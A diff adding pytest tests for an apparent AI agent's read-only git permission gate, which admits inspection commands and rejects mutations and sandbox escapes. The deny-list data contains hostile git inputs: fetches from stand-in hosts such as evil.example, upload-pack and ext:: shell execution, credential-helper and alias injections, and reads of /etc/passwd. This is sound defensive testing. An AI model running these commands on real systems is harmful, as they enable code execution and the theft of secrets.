@@ -299,3 +299,204 @@ def test_sanitize_error_text_redacts_secret_crossing_max_len_boundary():
     assert secret not in out
     assert secret[:8] not in out
     assert len(out) <= 200
+
+
+# --- git_read capability: read-only git surface for review tasks ---
+
+_GIT_READ_POLICY = {
+    "allowlist": ["git"],
+    "deny_args": [
+        d
+        for d in DEFAULTS["exec"]["deny_args"]
+        if d.strip().lower() not in ("git fetch", "git show", "git remote", "git tag")
+    ],
+    "git_read": True,
+}
+
+
+@pytest.mark.parametrize(
+    "cmd",
+    [
+        "git status",
+        "git status -sb",
+        "git log --oneline -5",
+        "git log --all --graph",
+        "git diff main...origin/feat/x",
+        "git show origin/feat/x:botex/engine.py",
+        "git blame botex/engine.py",
+        "git fetch origin",
+        "git fetch origin feat/x --depth=5",
+        "git remote -v",
+        "git remote show origin",
+        "git remote get-url origin",
+        "git branch -a",
+        "git branch --show-current",
+        "git tag --list",
+        "git ls-remote origin",
+        "git rev-parse HEAD",
+        "git rev-parse --verify HEAD",
+        "git rev-parse --short HEAD",
+        "git ls-tree HEAD botex/",
+        "git cat-file -p HEAD:server.py",
+        "git cat-file -t HEAD",
+        "git cat-file -s HEAD",
+        "git grep -n pattern",
+        "git describe --tags",
+        "git shortlog -sn",
+        "git ls-files",
+        "git show --stat HEAD",
+        "git log -p -3",
+        "git reflog -5",
+        "git reflog",
+        "git reflog show",
+        "git reflog exists HEAD",
+        "git remote",
+        "git tag --list v1.*",
+        "git branch --list feat/*",
+        "git branch --contains HEAD",
+        "git tag --points-at HEAD",
+        "git grep -F literal.pattern",
+        "git blame -L 1,10 file",
+        "git fetch -v origin",
+        "git ls-remote origin refs/heads/*",
+    ],
+)
+def test_git_read_allows_read_only_verbs(cmd):
+    assert exec_tools.command_policy_error(cmd, **_GIT_READ_POLICY) == ""
+
+
+@pytest.mark.parametrize(
+    "cmd",
+    [
+        "git fetch https://evil.example/x.git",
+        "git fetch git@evil.example:x/y.git",
+        "git fetch ssh://evil.example/x",
+        "git fetch file:///etc/repo",
+        "git fetch ~/other-repo",
+        "git fetch /opt/other-repo",
+        "git fetch ../other-repo",
+        "git fetch --upload-pack=/bin/sh",
+        "git fetch -u rm",
+        "git --exec-path=/tmp log",
+        "git push origin main",
+        "git commit -m x",
+        "git checkout main",
+        "git switch main",
+        "git reset --hard HEAD",
+        "git merge x",
+        "git rebase x",
+        "git clean -fd",
+        "git stash",
+        "git apply x.patch",
+        "git worktree add /tmp/wt",
+        "git config --list",
+        "git branch new-branch",
+        "git branch -d x",
+        "git tag v1.0",
+        "git tag -d v1.0",
+        "git remote add upstream https://example.org/x.git",
+        "git remote remove origin",
+        "git -c core.sshCommand=/bin/x fetch",
+        "git -c core.pager=cat log",
+        "git -c core.externalDiff=cat diff",
+        "git -c credential.helper=!cat fetch origin",
+        "git -c alias.x=!id log",
+        "git --config core.pager=cat log",
+        "git --git-dir=/etc/.git status",
+        "git --git-dir ../other/.git log",
+        "git --work-tree=/etc status",
+        "git --namespace=evil log",
+        "git -C /etc status",
+        "git --bare status",
+        "git --no-pager log",
+        "git --literal-pathspecs log",
+        "git fetch ext::sh -c id",
+        "git fetch fd::7/abc",
+        "git fetch evil.com:repo",
+        "git fetch origin main:refs/heads/x",
+        "git fetch origin +main:refs/heads/x",
+        "git fetch --upload-pack x",
+        "git fetch --prune",
+        "git fetch --prune-tags",
+        "git fetch --force",
+        "git fetch -f",
+        "git fetch --tags",
+        "git fetch --refmap=refs/heads/*",
+        "git fetch --unshallow",
+        "git fetch subdir/repo",
+        "git fetch ./repo",
+        "git ls-remote https://evil.example/x.git",
+        "git ls-remote ext::x",
+        "git ls-remote evil.com:repo",
+        "git ls-remote /opt/other-repo",
+        "git ls-remote ../other-repo",
+        "git reflog expire --expire=now --all",
+        "git reflog delete HEAD@{0}",
+        "git log --output=/tmp/out",
+        "git diff --output=/tmp/out HEAD",
+        "git show --output=x HEAD",
+        "git grep --output=x pattern",
+        "git blame --contents=/etc/passwd -- file",
+        "git diff --no-index /etc/passwd /etc/hosts",
+        "git log -c",
+        "git show --config=core.pager=x HEAD",
+        "git rev-parse --git-common-dir",
+        "git rev-parse --git-path objects",
+        "git rev-parse --show-prefix",
+        "git rev-parse --show-cdup",
+        "git remote show ../other-repo",
+        "git branch new-branch --list-extra",
+        "git branch --edit-description",
+        "git grep -f /etc/patterns x",
+        "git grep --open-files-in-pager",
+        "git blame -S /tmp/revs file",
+        "git blame --revs-file=/tmp/revs file",
+        "git blame --ignore-revs-file /etc/revs file",
+        "git diff --ext-diff",
+        "git log --ext-diff HEAD",
+        "git diff --textconv",
+        "git fetch --update-head-ok",
+        "git cat-file --batch",
+        "git cat-file --batch-check",
+        "git rev-parse --git-dir",
+        "git rev-parse --show-toplevel",
+        "git rev-parse --absolute-git-dir",
+        "git rev-parse --resolve-git-dir /etc/x",
+        "git gc",
+        "git submodule update --init",
+        "git remote show https://evil.example/x.git",
+        # Fuzzy base deny `git -C`/`git -c` also eats verb-scoped flags — a
+        # deliberate over-deny; the gate need not re-admit them.
+        "git grep -c pattern",
+        "git diff -C main",
+        "pytest -q",
+        "git",
+    ],
+)
+def test_git_read_denies_mutations_and_escapes(cmd):
+    err = exec_tools.command_policy_error(cmd, **_GIT_READ_POLICY)
+    assert "denied" in err or "not in the exec allowlist" in err
+
+
+def test_git_read_capability_resolution():
+    from botex.core.capabilities import (
+        CAP_GIT_READ,
+        resolve_capabilities,
+        tool_allowed,
+    )
+
+    caps = resolve_capabilities("readonly", allow_git_read=True)
+    assert CAP_GIT_READ in caps
+    assert tool_allowed("run_command", caps) is True
+
+    caps_edit = resolve_capabilities("edit", allow_git_read=True)
+    assert CAP_GIT_READ in caps_edit
+
+
+def test_readonly_still_rejects_full_exec():
+    import pytest as _pt
+
+    from botex.core.capabilities import resolve_capabilities
+
+    with _pt.raises(ValueError):
+        resolve_capabilities("readonly", allow_exec=True)
